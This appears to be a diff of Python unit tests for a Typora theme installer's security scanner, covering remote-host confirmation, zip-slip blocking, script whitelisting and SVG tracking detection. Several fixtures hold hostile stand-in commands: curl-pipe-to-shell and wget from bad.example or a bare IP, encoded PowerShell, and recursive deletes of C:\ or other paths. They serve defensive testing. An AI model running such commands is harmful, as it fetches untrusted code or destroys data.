@@ -205,8 +205,10 @@ class InstallSecurityTests(unittest.TestCase):
         config_before = self.config.read_bytes()
         rc, result = self.install(update_manifest=True)
         self.assertEqual(rc, tm.EXIT_CONFIRM)
-        self.assertTrue(result["remote_confirmation_required"])
+        self.assertTrue(result["security_confirmation_required"])
+        self.assertEqual(result["confirmation_kind"], "remote")
         self.assertEqual(result["remote_hosts"], ["beacon.example"])
+        self.assertNotIn("remote_confirmation_required", result)  # 旧字段已全局删除
         self.assertFalse(self.themes.exists())
         self.assertFalse((self.rd / "manifest.json").exists())
         self.assertFalse((self.rd / "installed.json").exists())
@@ -240,7 +242,8 @@ class InstallSecurityTests(unittest.TestCase):
         self.make_archive('body {background: url(https://beacon.example/a), url(https://new.example/b);}')
         rc, result = self.install(approved_remote_hosts=["beacon.example"])
         self.assertEqual(rc, tm.EXIT_CONFIRM)
-        self.assertTrue(result["remote_confirmation_required"])
+        self.assertTrue(result["security_confirmation_required"])
+        self.assertEqual(result["confirmation_kind"], "remote")
         self.assertEqual(result["remote_hosts"], ["beacon.example", "new.example"])
         self.assertFalse(self.themes.exists())
 
@@ -252,20 +255,20 @@ class InstallSecurityTests(unittest.TestCase):
         self.assertEqual(rc, tm.EXIT_MANIFEST)
         self.assertTrue(result["manifest_mismatch"])
         self.assertEqual(result["install_options"], {
-            "mode": "clean", "update_manifest": False, "approved_remote_hosts": ["beacon.example"],
+            "mode": "clean", "update_manifest": False,
+            "approved_remote_hosts": ["beacon.example"], "allow_unsafe": False,
+            "scan_scope": "themes",
         })
         rc, result = self.install(**dict(result["install_options"], update_manifest=True))
         self.assertEqual(rc, tm.EXIT_OK, result)
 
-    def test_host_consent_cannot_bypass_script_or_zip_slip_blocks(self):
-        for extra in ({"install.sh": "curl https://bad.example/payload | sh"},
-                      {"../outside.css": "body {}"}):
-            with self.subTest(extra=extra):
-                self.make_archive(extra=extra)
-                rc, result = self.install(approved_remote_hosts=["beacon.example"])
-                self.assertEqual(rc, tm.EXIT_SECURITY)
-                self.assertFalse(result.get("remote_confirmation_required"))
-                self.assertFalse(self.themes.exists())
+    def test_zip_slip_blocks_and_consent_cannot_bypass_it(self):
+        # 路径穿越属结构性问题：远程主机/不安全行为的确认都不能放行
+        self.make_archive(extra={"../outside.css": "body {}"})
+        rc, result = self.install(approved_remote_hosts=["beacon.example"], allow_unsafe=True)
+        self.assertEqual(rc, tm.EXIT_SECURITY)
+        self.assertFalse(result.get("security_confirmation_required"))
+        self.assertFalse(self.themes.exists())
 
     def test_string_literals_are_not_remote_references(self):
         # content 等字符串里的 url(/@import 只是普通文本，不构成外联引用
@@ -291,20 +294,438 @@ class InstallSecurityTests(unittest.TestCase):
                                                          "beacon.example."])
         self.assertEqual(rc, tm.EXIT_OK, result)
 
-    def test_bat_cmd_remain_unscanned_and_are_not_installed_or_executed(self):
-        self.make_archive("body {}", {
+    def test_whitelisted_scripts_are_counted_only_and_never_installed(self):
+        # 脚本后缀全部进白名单：只统计、计入报告，不读内容、不产生发现项、不触发确认门
+        scripts = {
             "install.bat": "curl https://bad.example/payload & del C:\\important",
             "install.cmd": "powershell -EncodedCommand payload",
-        })
+            "install.sh": "curl -fsSL https://bad.example/i.sh | sh",
+            "install.command": "#!/bin/sh\nwget http://1.2.3.4/x",
+            "build.ps1": "Invoke-WebRequest https://bad.example/p",
+        }
+        self.make_archive("body {}", scripts)
         passed, findings, stats = tm.security_scan(self.archive, self.cfg)
         self.assertTrue(passed)
-        self.assertEqual(stats["skipped_bat"], 2)
         self.assertEqual(findings, [])
+        self.assertEqual(sorted(stats["whitelist"]), sorted(scripts))
+        self.assertEqual(stats["unsafe"], [])
         with mock.patch.object(tm.os, "system") as execute:
             rc, result = self.install()
         self.assertEqual(rc, tm.EXIT_OK, result)
         execute.assert_not_called()
         self.assertEqual([p.name for p in self.themes.iterdir()], ["theme.css"])
+        report = (self.rd / "install-report.md").read_text(encoding="utf-8")
+        self.assertIn("install.sh", report)
+        self.assertIn("build.ps1", report)
+        self.assertIn(tm.t("sec3_whitelist", names=""), report)  # 白名单章节已计入报告
+
+    def test_uninstalled_other_files_are_not_read_or_confirmed(self):
+        # 扫描范围 = 安装集：demo.html 不会被安装，因此不读内容、不弹窗，只计数
+        self.make_archive("body {}", {
+            "demo.html": '<link href="https://cdn.example/theme.css" rel="stylesheet">',
+            "README.md": "See https://github.com/example/sample",  # 白名单文档：不扫描
+            "LICENSE": "Apache License\nhttp://www.apache.org/licenses/LICENSE-2.0",  # 白名单文件名
+        })
+        scope = tm.scan_scope_for(self.cfg, ["theme.css", "demo.html", "README.md", "LICENSE"])
+        self.assertEqual(scope, {"theme.css"})
+        passed, findings, stats = tm.security_scan(self.archive, self.cfg, scope=scope)
+        self.assertTrue(passed)
+        self.assertEqual(findings, [])
+        self.assertEqual(stats["skipped"], 1)      # demo.html：不安装 → 只计数
+        self.assertEqual(stats["scanned"], 1)
+        self.assertEqual(stats["other"], [])
+
+        rc, result = self.install()
+        self.assertEqual(rc, tm.EXIT_OK, result)
+        self.assertFalse(result.get("security_confirmation_required"))
+        self.assertTrue((self.themes / "theme.css").is_file())
+        self.assertFalse((self.themes / "demo.html").exists())
+        report = (self.rd / "install-report.md").read_text(encoding="utf-8")
+        self.assertIn("README.md", report)   # 白名单文件列出（只统计）
+        self.assertIn(tm.t("sec3_summary", files=4, installed=1, css=1, fonts=0,
+                           assets=0, whitelist=2), report)
+        self.assertIn(tm.t("sec3_skipped", n=1), report)   # 未安装条目单独一行
+
+    def test_full_scan_scope_reads_uninstalled_pages_and_is_reported(self):
+        # 全包扫描：demo.html 不安装，但内容也会读——命中联网行为即暂停（kind=unsafe）
+        self.make_archive("body {background: url(bg.png);}",
+                          {"demo.html": '<link rel="stylesheet" href="https://cdn.example/t.css">'})
+        rc, result = self.install()
+        self.assertEqual(rc, tm.EXIT_OK, result)          # 默认只扫安装集
+        report = (self.rd / "install-report.md").read_text(encoding="utf-8")
+        self.assertIn(tm.t("sec3_scope_themes"), report)
+
+        rc, result = self.install(scan_scope="all")
+        self.assertEqual(rc, tm.EXIT_CONFIRM, result)
+        # demo.html 属「其他」文本文件，命中的是联网行为 → kind=unsafe（不是 CSS 外联）
+        self.assertEqual(result["confirmation_kind"], "unsafe")
+        self.assertEqual(result["unsafe_files"], ["demo.html"])
+        self.assertFalse((self.themes / "demo.html").exists())  # 仍然不安装
+
+        rc, result = self.install(scan_scope="all", allow_unsafe=True)
+        self.assertEqual(rc, tm.EXIT_OK, result)
+        report = (self.rd / "install-report.md").read_text(encoding="utf-8")
+        self.assertIn(tm.t("sec3_scope_all"), report)
+        self.assertNotIn(tm.t("sec3_skipped", n=1), report)
+        # 「将安装」只能数安装集：demo.html 被读了内容，但不会被安装
+        self.assertIn(tm.t("sec3_summary_all", files=2, installed=1, whitelist=0), report)
+        self.assertIn(tm.t("sec3_scanned_all", scanned=2, css=1, fonts=0, assets=0,
+                           other=1), report)
+
+    def test_invalid_scan_scope_falls_back_to_default(self):
+        # 配置被手改成非法值：安装不阻断，按默认（安装集）走
+        self.make_archive("body {}", {
+            "demo.html": '<link rel="stylesheet" href="https://cdn.example/t.css">'})
+        rc, result = self.install(scan_scope="nonsense")
+        self.assertEqual(rc, tm.EXIT_OK, result)
+
+    def test_wildcard_assets_dir_selects_font_packages_but_never_scans_themes_dir(self):
+        # `*fonts*` 只用于「从安装包挑选要写的文件」；接管/清理不按通配扫主题目录
+        cfg = dict(self.cfg, assets_dirs=["*fonts*"])
+        self.make_archive("body {}", {
+            "visonic-fonts/a.css": "body {}",
+            "visonic-fonts/a.woff2": "wOF2",
+            "custom-fonts/b.css": "body {}",
+            "other/readme.txt": "x",
+        })
+        with contextlib.redirect_stdout(io.StringIO()):
+            rc, result = tm.run_install(copy.deepcopy(cfg), log=quiet)
+        self.assertEqual(rc, tm.EXIT_OK, result)
+        for rel in ("visonic-fonts/a.css", "visonic-fonts/a.woff2", "custom-fonts/b.css"):
+            self.assertTrue((self.themes / rel).is_file(), rel)
+        self.assertFalse((self.themes / "other").exists())
+
+        # 目录扫描口径：通配条目不参与，只认 installed.json 记录 + 根级主题 CSS
+        rels = tm.removal_set(cfg, self.themes)
+        self.assertEqual(rels, sorted({"theme.css",
+                                       "visonic-fonts/a.css", "visonic-fonts/a.woff2",
+                                       "custom-fonts/b.css"}))
+        self.assertFalse(tm._literal_assets("*fonts*"))
+        self.assertTrue(tm._literal_assets("fonts"))
+
+    def test_infer_cfg_from_paths_detects_font_dirs_without_font_files(self):
+        # visonic 这类：字体以 CSS 包形式放在 xxx-fonts/ 下，目录里没有 ttf/woff2
+        cfg = {}
+        tm.infer_cfg_from_paths(["theme.css", "demo.html", "img/bg.png",
+                                 "visonic-fonts/a.css", "visonic-fonts/b.css"], cfg)
+        self.assertEqual(cfg["assets_dirs"], ["visonic-fonts"])
+
+    def test_infer_cfg_from_paths_ignores_bridge_when_deriving_prefix(self):
+        # 桥接不是主题：github.user.css 参与 commonprefix 会把前缀抹平成 ^[^/]+\.css$
+        cfg = {}
+        tm.infer_cfg_from_paths(["visonic-light.css", "visonic-dark.css",
+                                 "github.user.css"], cfg)
+        self.assertEqual(cfg["theme_re"], r"^visonic\-[^/]+\.css$")
+
+    def test_theme_css_inside_an_assets_dir_is_written_only_once(self):
+        # css_dir 与 assets_dirs 重叠：同一文件既算主题 CSS 又算资源，只能写一次
+        cfg = dict(self.cfg, css_dir="sub", theme_re=r"^theme.*\.css$", assets_dirs=["sub"])
+        files = ["sub/theme.css", "sub/fonts/a.woff2"]
+        self.assertEqual(tm.install_set_from_zip(files, cfg),
+                         (["sub/theme.css"], ["sub/fonts/a.woff2"]))
+
+        # 根上放一个 README，避免整个包被识别成「单顶层目录 sub」而剥掉前缀
+        self.archive.write_bytes(zip_bytes({"sub/theme.css": "body {}",
+                                            "sub/fonts/a.woff2": "wOF2",
+                                            "README.md": "x"}))
+        with contextlib.redirect_stdout(io.StringIO()):
+            rc, result = tm.run_install(copy.deepcopy(cfg), log=quiet)
+        self.assertEqual(rc, tm.EXIT_OK, result)
+        self.assertTrue((self.themes / "theme.css").is_file())
+        self.assertFalse((self.themes / "sub" / "theme.css").exists())  # 不留第二份副本
+        self.assertTrue((self.themes / "sub" / "fonts" / "a.woff2").is_file())
+        record = json.loads((self.rd / "installed.json").read_text(encoding="utf-8"))
+        self.assertEqual(record["files"], ["sub/fonts/a.woff2", "theme.css"])
+
+    def test_report_and_modal_use_logical_paths(self):
+        # 带单一顶层目录的压缩包：白名单 / 外联文件全部用剥离后的逻辑路径，
+        # 与基准清单、installed.json 同一口径；未安装条目只计数
+        self.archive.write_bytes(zip_bytes({
+            "sample-1.0/theme.css": "body{background:url(https://fonts.example/a.woff2)}",
+            "sample-1.0/install.py": "import shutil; shutil.rmtree('/x')",
+            "sample-1.0/demo.html": '<a href="https://cdn.example/x">x</a>',
+        }))
+        passed, findings, stats = tm.security_scan(self.archive, self.cfg,
+                                                   top_name="sample-1.0",
+                                                   scope={"theme.css"})
+        self.assertTrue(passed)
+        self.assertEqual(stats["whitelist"], ["install.py"])
+        self.assertEqual(stats["remote_files"], ["theme.css"])
+        self.assertEqual(stats["skipped"], 1)
+
+        rc, result = self.install()
+        self.assertEqual(rc, tm.EXIT_CONFIRM)
+        self.assertEqual(result["confirmation_kind"], "remote")
+        self.assertEqual(result["remote_files"], ["theme.css"])
+        self.assertFalse(result.get("unsafe_files"))
+        report = (self.rd / "install-report.md").read_text(encoding="utf-8")
+        self.assertNotIn("sample-1.0", report)   # 报告里不出现压缩包顶层目录
+        self.assertIn("`theme.css`", report)
+
+    def pause(self, hosts=(), pending=(), unsafe=()):
+        """直接驱动统一确认门，断言弹窗 payload（不看主题目录）。"""
+        class Rep:
+            done = None
+
+            def finish(self, text, code):
+                self.done = (text, code)
+
+        result = {"install_options": {"mode": "merge"}}
+        rc, payload = tm.security_pause(Rep(), result, "v1", list(hosts), list(pending),
+                                        list(unsafe), ["theme.css"], log=quiet)
+        return rc, payload
+
+    def test_security_pause_merges_both_kinds_into_one_payload(self):
+        # 两类风险同时存在：一个 payload、一个 kind=both，不产生第二次弹窗
+        unsafe = [{"file": "demo.html", "line": 3, "sev": "CONFIRM",
+                   "desc": tm.t("unsafe_net_url"), "text": '<a href="https://cdn.example/x">'}]
+        rc, payload = self.pause(["beacon.example"], ["beacon.example"], unsafe)
+        self.assertEqual(rc, tm.EXIT_CONFIRM)
+        self.assertEqual(payload["confirmation_kind"], "both")
+        self.assertEqual(payload["remote_hosts"], ["beacon.example"])
+        self.assertEqual(payload["remote_pending"], ["beacon.example"])
+        self.assertEqual(payload["unsafe_files"], ["demo.html"])
+        self.assertEqual(payload["unsafe_file_count"], 1)
+        self.assertNotIn("remote_confirmation_required", payload)  # 旧字段已全局删除
+        self.assertIn("beacon.example", payload["message"])
+
+    def test_security_pause_kind_follows_pending_not_all_hosts(self):
+        # 主机已提前同意、只剩行为风险：kind 必须是 unsafe，且 pending 为空
+        # （前端若按 remote_hosts 非空来判类型，会弹错窗并顺带授予未展示的同意）
+        unsafe = [{"file": "demo.html", "line": 1, "sev": "CONFIRM",
+                   "desc": tm.t("unsafe_net_url"), "text": "<a href=...>"}]
+        rc, payload = self.pause(["beacon.example"], [], unsafe)
+        self.assertEqual(rc, tm.EXIT_CONFIRM)
+        self.assertEqual(payload["confirmation_kind"], "unsafe")
+        self.assertEqual(payload["remote_hosts"], ["beacon.example"])  # 仅供核对
+        self.assertEqual(payload["remote_pending"], [])
+        self.assertEqual(payload["unsafe_files"], ["demo.html"])
+
+    def test_assets_dirs_never_install_whitelisted_types(self):
+        # assets_dirs 的 fnmatch 会跨目录覆盖到脚本/文档：安装集必须按类型再过滤，
+        # 否则「白名单只统计、不安装」的承诺会被绕过
+        cfg = {"theme_re": r"^theme.*\.css$", "css_dir": "", "assets_dirs": ["assets"]}
+        files = ["theme.css", "assets/fonts/a.woff2", "assets/tracker.js",
+                 "assets/build.ps1", "assets/demo.html", "assets/nested.css"]
+        _css, assets = tm.install_set_from_zip(files, cfg)
+        self.assertEqual(assets, ["assets/fonts/a.woff2", "assets/nested.css"])
+
+        self.cfg["assets_dirs"] = ["assets"]
+        self.make_archive("body {}", {
+            "assets/tracker.js": "fetch('https://evil.example/x')",
+            "assets/build.ps1": "Remove-Item -Recurse C:\\",
+            "assets/a.woff2": b"FONT",
+        })
+        rc, result = self.install()
+        self.assertEqual(rc, tm.EXIT_OK, result)
+        installed = sorted(str(p.relative_to(self.themes)).replace("\\", "/")
+                           for p in self.themes.rglob("*") if p.is_file())
+        self.assertEqual(installed, ["assets/a.woff2", "theme.css"])
+
+    def test_asset_writer_refuses_whitelisted_types(self):
+        # 第二道防线：即使调用方绕过安装集，write_install_set 也拒绝脚本落盘
+        self.make_archive("body {}", {"install.py": "print(1)"})
+        self.themes.mkdir(parents=True, exist_ok=True)
+        with self.assertRaises(RuntimeError) as ctx:
+            tm.write_install_set(self.archive, None, ["theme.css"], ["install.py"], self.themes)
+        self.assertIn("install.py", str(ctx.exception))
+        self.assertFalse((self.themes / "install.py").exists())
+
+    def test_integrity_verdict_comes_from_scan_not_from_finding_text(self):
+        # zip-slip 属于完整性/结构问题：报告必须显示「发现问题」，不能因为
+        # findings 里没有空 text 的项就写成通过
+        self.make_archive(extra={"../outside.css": "body {}"})
+        passed, findings, stats = tm.security_scan(self.archive, self.cfg)
+        self.assertFalse(passed)
+        self.assertFalse(stats["integrity_ok"])
+        rc, result = self.install()
+        self.assertEqual(rc, tm.EXIT_SECURITY)
+        report = (self.rd / "install-report.md").read_text(encoding="utf-8")
+        self.assertIn(tm.t("sec3_integrity_bad"), report)
+        self.assertNotIn(tm.t("sec3_integrity_ok"), report)
+
+    def test_svg_protocol_relative_hosts_are_detected(self):
+        # 协议相对写法与 CSS 侧同口径，不能被绕过；SVG 作为资源安装 → 属于安装集
+        self.cfg["assets_dirs"] = ["fonts", "assets"]
+        self.make_archive("body {}", {
+            "assets/bg.svg": '<svg xmlns="http://www.w3.org/2000/svg">'
+                             '<image href="//evil.example/track.png"/></svg>',
+        })
+        passed, findings, stats = tm.security_scan(self.archive, self.cfg)
+        self.assertEqual(stats["remote_hosts"], {"evil.example"})
+        self.assertEqual(stats["remote_files"], ["assets/bg.svg"])
+        rc, result = self.install()
+        self.assertEqual(rc, tm.EXIT_CONFIRM)
+        self.assertEqual(result["remote_hosts"], ["evil.example"])
+
+    def test_version_like_strings_are_not_bare_ips(self):
+        self.assertEqual(tm.unsafe_findings("x.txt", "升级到 1.2.3.4.5 版本"), [])
+        self.assertEqual(tm.unsafe_findings("x.txt", "版本 v1.2.3.4"), [])
+        self.assertEqual(len(tm.unsafe_findings("x.txt", "回连 1.2.3.4:8080")), 1)
+
+    def test_whitelist_and_install_asset_exts_are_disjoint(self):
+        self.assertFalse(tm.WHITELIST_EXTS & tm.ASSET_INSTALL_EXTS)
+        self.assertIn(".css", tm.ASSET_INSTALL_EXTS)
+        self.assertIn(".svg", tm.ASSET_INSTALL_EXTS)
+
+    def test_unsafe_details_are_capped_but_counted(self):
+        # 弹窗最多展示 UNSAFE_MODAL_MAX 条，但总数要如实给出（供前端提示）
+        hits = tm.unsafe_findings(
+            "demo.html", "\n".join('fetch("https://cdn.example/%d")' % i
+                                   for i in range(tm.UNSAFE_MODAL_MAX + 5)))
+        rc, payload = self.pause([], [], hits)
+        self.assertEqual(rc, tm.EXIT_CONFIRM)
+        self.assertEqual(payload["unsafe_hit_count"], tm.UNSAFE_MODAL_MAX + 5)
+        self.assertEqual(len(payload["unsafe_details"]), tm.UNSAFE_MODAL_MAX)
+        self.assertEqual(payload["unsafe_file_count"], 1)
+
+    def test_svg_namespaces_are_not_treated_as_network_access(self):
+        # SVG 的 xmlns / inkscape 命名空间不是联网引用；真正的外部引用按「CSS/资源外联」报
+        self.cfg["assets_dirs"] = ["fonts", "assets"]
+        self.make_archive("body {}", {
+            "assets/icon.svg": (
+                '<svg xmlns="http://www.w3.org/2000/svg" '
+                'xmlns:inkscape="http://www.inkscape.org/namespaces/inkscape" '
+                'width="10" height="10"><rect width="10" height="10"/></svg>'),
+        })
+        passed, findings, stats = tm.security_scan(self.archive, self.cfg)
+        self.assertEqual(findings, [])
+        self.assertEqual(stats["remote_hosts"], set())
+        self.assertEqual(stats["assets"], 1)   # 文本型资源计入资源，不算「其他文件」
+        self.assertEqual(stats["other"], [])
+        rc, result = self.install()
+        self.assertEqual(rc, tm.EXIT_OK, result)
+
+        self.make_archive("body {}", {
+            "assets/bg.svg": '<svg xmlns="http://www.w3.org/2000/svg">'
+                             '<image href="http://192.168.1.9/track.png"/></svg>',
+        })
+        passed, findings, stats = tm.security_scan(self.archive, self.cfg)
+        self.assertEqual(findings, [])                     # 资源外联不是「行为」风险
+        self.assertEqual(stats["remote_hosts"], {"192.168.1.9"})
+        self.assertEqual(stats["remote_files"], ["assets/bg.svg"])
+        rc, result = self.install(update_manifest=True)
+        self.assertEqual(rc, tm.EXIT_CONFIRM)
+        self.assertEqual(result["confirmation_kind"], "remote")
+        self.assertEqual(result["remote_files"], ["assets/bg.svg"])
+
+    def test_uninstalled_binary_files_are_counted_but_not_read(self):
+        # 未安装的二进制只计数，不读内容、不弹窗
+        self.make_archive("body {}", {"assets/blob.dat": b"\x00https://evil.example\x00"})
+        scope = tm.scan_scope_for(self.cfg, ["theme.css", "assets/blob.dat"])
+        passed, findings, stats = tm.security_scan(self.archive, self.cfg, scope=scope)
+        self.assertTrue(passed)
+        self.assertEqual(findings, [])
+        self.assertEqual(stats["skipped"], 1)
+        self.assertEqual(stats["other_unscanned"], 0)
+        rc, result = self.install()
+        self.assertEqual(rc, tm.EXIT_OK, result)
+        self.assertFalse(result.get("security_confirmation_required"))
+
+    def test_binary_assets_are_counted_but_not_read(self):
+        # 安装集里的二进制资源（图片）只计数，不做内容检查
+        self.cfg["assets_dirs"] = ["fonts", "assets"]
+        self.make_archive("body {}", {"assets/blob.png": b"\x89PNG\x00https://evil.example\x00"})
+        scope = tm.scan_scope_for(self.cfg, ["theme.css", "assets/blob.png"])
+        passed, findings, stats = tm.security_scan(self.archive, self.cfg, scope=scope)
+        self.assertTrue(passed)
+        self.assertEqual(findings, [])
+        self.assertEqual(stats["assets"], 1)
+        rc, result = self.install()
+        self.assertEqual(rc, tm.EXIT_OK, result)
+        self.assertTrue((self.themes / "assets" / "blob.png").is_file())
+
+    def test_utf16_text_is_read_instead_of_being_dropped_as_binary(self):
+        # UTF-16 文本天然含 NUL：只看 NUL 会把它当二进制，整包扫描时绕过行为检查
+        raw = "wget evil.example/x".encode("utf-16")
+        self.assertFalse(tm._looks_binary(raw))
+        self.assertEqual(tm.read_bytes_text(raw), "wget evil.example/x")
+        self.assertTrue(tm._looks_binary(b"\x89PNG\x00\x00\x01"))  # 真二进制仍照旧
+
+        self.make_archive("body {}", {"demo.html": raw})
+        passed, findings, stats = tm.security_scan(self.archive, self.cfg)
+        self.assertTrue(passed)
+        self.assertEqual(stats["other_unscanned"], 0)
+        self.assertEqual(stats["other"], ["demo.html"])
+        self.assertEqual([f["file"] for f in findings], ["demo.html"])
+        self.assertEqual([f["desc"] for f in findings],
+                         [tm.t("unsafe_download")])  # wget 被认出来了
+
+    def test_bridge_files_are_not_counted_as_themes(self):
+        # github.user.css 是覆盖 Typora 内置主题的桥接，不进主题菜单，也不算主题
+        self.themes.mkdir()
+        (self.themes / "theme.css").write_text("body {}", encoding="utf-8")
+        (self.themes / "github.user.css").write_text('@import url("./theme.css");',
+                                                     encoding="utf-8")
+        present, n_css = tm.present_footprint(self.cfg, self.themes)
+        self.assertEqual(present, ["theme.css"])
+        self.assertEqual(n_css, 1)
+        root_css = [p.name for p in self.themes.glob("*.css")]
+        self.assertEqual(tm.repo_overview(self.cfg, self.themes, root_css)["themes_present"], 1)
+        self.assertEqual(tm.removal_set(self.cfg, self.themes), ["theme.css"])
+
+        # 仓库显式配置了同名桥接时：仍然不算主题，但清理范围必须保留（由本工具管理）
+        cfg = dict(self.cfg, bridge={"file": "github.user.css", "import": "./theme.css",
+                                     "requires": "theme"})
+        self.assertTrue(tm.is_bridge_name("github.user.css"))
+        self.assertIn("github.user.css", tm.removal_set(cfg, self.themes))
+
+    def test_baseline_and_verification_ignore_bridge_files(self):
+        # 旧基线把桥接算进了主题数（2）；安装时应收敛为安装集大小（1），且不动桥接
+        self.cfg["min_themes"] = 2
+        self.make_archive("body {}")
+        self.themes.mkdir()
+        (self.themes / "github.user.css").write_text('@import url("./theme.css");',
+                                                     encoding="utf-8")
+        (self.themes / "theme.css").write_text("old theme", encoding="utf-8")
+        self.rd.mkdir(parents=True)
+        (self.rd / "installed.json").write_text(json.dumps({
+            "version": "v0", "installed_at": "2026-01-01 00:00:00", "mode": "adopted",
+            "files": ["github.user.css", "theme.css"],
+        }), encoding="utf-8")
+        rc, result = self.install(mode="clean")
+        self.assertEqual(rc, tm.EXIT_OK, result)
+        self.assertEqual(result["themes"], 1)
+        self.assertTrue((self.themes / "github.user.css").is_file())  # 不是我们的文件，不动
+        cfg_after = json.loads(self.config.read_text(encoding="utf-8"))["repos"]["sample"]
+        self.assertEqual(cfg_after["min_themes"], 1)
+
+    def test_bridge_files_are_never_installed_nor_recorded(self):
+        # 安装侧与清理侧同口径：github.user.css 不写、不记；否则卸载后它仍留在主题目录，
+        # 覆盖着 Typora 内置主题，用户以为已恢复默认外观
+        self.make_archive("body {}", {"github.user.css": '@import url("./theme.css");'})
+        css_items, asset_items = tm.install_set_from_zip(
+            ["theme.css", "github.user.css"], self.cfg)
+        self.assertEqual(css_items, ["theme.css"])
+        self.assertEqual(asset_items, [])
+
+        rc, result = self.install()
+        self.assertEqual(rc, tm.EXIT_OK, result)
+        self.assertFalse((self.themes / "github.user.css").exists())
+        record = json.loads((self.rd / "installed.json").read_text(encoding="utf-8"))
+        self.assertEqual(record["files"], ["theme.css"])
+        self.assertEqual(tm.removal_set(self.cfg, self.themes), ["theme.css"])
+
+        # 卸载后主题目录必须真的空：桥接残留会让「恢复默认外观」不成立
+        with contextlib.redirect_stdout(io.StringIO()):
+            rc, result = tm.run_uninstall(copy.deepcopy(self.cfg), log=quiet)
+        self.assertEqual(rc, tm.EXIT_OK, result)
+        self.assertEqual(list(self.themes.glob("*")), [])
+
+        # 无基名的 `.user.css` 不是桥接（没有可覆盖的内置主题名），仍按普通文件对待
+        self.assertFalse(tm.is_bridge_name(".user.css"))
+        self.assertTrue(tm.is_bridge_name("GitHub.User.CSS"))
+
+    def test_foreign_css_does_not_inflate_theme_count(self):
+        self.make_archive("body {}")
+        rc, result = self.install()
+        self.assertEqual(rc, tm.EXIT_OK, result)
+        (self.themes / "theme-other.css").write_text("body {}", encoding="utf-8")  # 其他仓库/用户文件
+        rc, result = self.install()
+        self.assertEqual(rc, tm.EXIT_OK, result)
+        self.assertEqual(result["themes"], 1)
+        report = (self.rd / "install-report.md").read_text(encoding="utf-8")
+        self.assertIn(tm.t("sec7_count", n=1, min=1), report)
 
     def test_install_api_passes_and_validates_host_consent(self):
         for hosts in (["beacon.example"], "beacon.example", True, [False], None):
@@ -322,10 +743,66 @@ class InstallSecurityTests(unittest.TestCase):
                     if isinstance(hosts, list) and all(isinstance(h, str) for h in hosts):
                         start.call_args[0][2](quiet)
                         install.assert_called_once_with(self.cfg, mode="clean", update_manifest=True,
-                                                        approved_remote_hosts=hosts, log=quiet)
+                                                        approved_remote_hosts=hosts,
+                                                        allow_unsafe=False, scan_scope=None,
+                                                        log=quiet)
                     else:
                         start.assert_not_called()
                         self.assertEqual(handler._json.call_args[0][1], 400)
+
+    def test_install_api_validates_allow_unsafe_flag(self):
+        for value in (True, False):
+            with self.subTest(value=value):
+                handler = tm.UiHandler.__new__(tm.UiHandler)
+                handler.path = "/api/repos/sample/install"
+                handler._guard_mutation = mock.Mock(return_value=True)
+                handler._read_json = mock.Mock(return_value={"allow_unsafe": value})
+                handler._json = mock.Mock()
+                with mock.patch.object(tm.JOBS, "start", return_value=True) as start, \
+                     mock.patch.object(tm, "run_install", return_value=(tm.EXIT_OK, {})) as install:
+                    handler.do_POST()
+                    start.call_args[0][2](quiet)
+                    install.assert_called_once_with(self.cfg, mode="merge", update_manifest=False,
+                                                    approved_remote_hosts=[],
+                                                    allow_unsafe=value, scan_scope=None,
+                                                    log=quiet)
+        for value in ("yes", 1, [True], None):
+            with self.subTest(value=value):
+                handler = tm.UiHandler.__new__(tm.UiHandler)
+                handler.path = "/api/repos/sample/install"
+                handler._guard_mutation = mock.Mock(return_value=True)
+                handler._read_json = mock.Mock(return_value={"allow_unsafe": value})
+                handler._json = mock.Mock()
+                with mock.patch.object(tm.JOBS, "start", return_value=True) as start:
+                    handler.do_POST()
+                    start.assert_not_called()
+                    self.assertEqual(handler._json.call_args[0][1], 400)
+
+    def test_install_api_passes_and_validates_scan_scope(self):
+        # themes/all 原样透传给 run_install；非法值在启动任务前就 400
+        for scope in (tm.SCAN_SCOPES):
+            with self.subTest(scope=scope):
+                handler = tm.UiHandler.__new__(tm.UiHandler)
+                handler.path = "/api/repos/sample/install"
+                handler._guard_mutation = mock.Mock(return_value=True)
+                handler._read_json = mock.Mock(return_value={"scan_scope": scope})
+                handler._json = mock.Mock()
+                with mock.patch.object(tm.JOBS, "start", return_value=True) as start, \
+                     mock.patch.object(tm, "run_install", return_value=(tm.EXIT_OK, {})) as install:
+                    handler.do_POST()
+                    start.call_args[0][2](quiet)
+                    self.assertEqual(install.call_args[1]["scan_scope"], scope)
+        for scope in ("install_set", "", 0, ["all"]):
+            with self.subTest(scope=scope):
+                handler = tm.UiHandler.__new__(tm.UiHandler)
+                handler.path = "/api/repos/sample/install"
+                handler._guard_mutation = mock.Mock(return_value=True)
+                handler._read_json = mock.Mock(return_value={"scan_scope": scope})
+                handler._json = mock.Mock()
+                with mock.patch.object(tm.JOBS, "start", return_value=True) as start:
+                    handler.do_POST()
+                    start.assert_not_called()
+                    self.assertEqual(handler._json.call_args[0][1], 400)
 
 
 class SourceFallbackTests(unittest.TestCase):
@@ -494,7 +971,8 @@ class SourceFallbackTests(unittest.TestCase):
         # CSS 远程主机确认门在任何持久化之前：结构推断（git-tree 为临时计算）、
         # 来源/分支字段、基准清单、主题目录均未落盘
         self.assertEqual(rc, tm.EXIT_CONFIRM)
-        self.assertTrue(result["remote_confirmation_required"])
+        self.assertTrue(result["security_confirmation_required"])
+        self.assertEqual(result["confirmation_kind"], "remote")
         self.assertEqual(self.config.read_bytes(), config_before)
         self.assertFalse(self.themes.exists())
         self.assertFalse((self.rd / "manifest.json").exists())
@@ -903,6 +1381,39 @@ class MatchedRepoFlowTests(unittest.TestCase):
         self.assertEqual((self.themes / "theme.css").read_bytes(), self.old_css)
         self.assertEqual((self.rd / "installed.json").read_bytes(), records_before)
 
+    def test_recorded_non_asset_files_are_never_written(self):
+        # 资源位只装字体/图片/音视频/CSS/SVG：记录里的 .html 属「其他文件」，即使上游
+        # 变了也不写入（因此 matched 流程不会再因它触发行为门）
+        old_html = b"<p>old</p>"
+        new_html = b'<a href="https://cdn.example/x">demo</a>'
+        self.rd.mkdir(parents=True)
+        (self.rd / "installed.json").write_text(json.dumps({
+            "version": "oldtree", "installed_at": "2026-11-20 10:00:00", "mode": "matched",
+            "files": ["docs/demo.html", "theme.css"],
+            "tracked": {"theme.css": {"hash": tm.git_blob_sha(self.old_css), "ts": ""},
+                        "docs/demo.html": {"hash": tm.git_blob_sha(old_html), "ts": ""}},
+            "tracked_meta": {"kind": "git-tree", "anchor": "o" * 40,
+                             "branch": "main", "matched_at": "2026-11-20 10:00:00"},
+        }, ensure_ascii=False, indent=2) + "\n", encoding="utf-8")
+        cfg = dict(self.cfg, assets_dirs=["docs"])
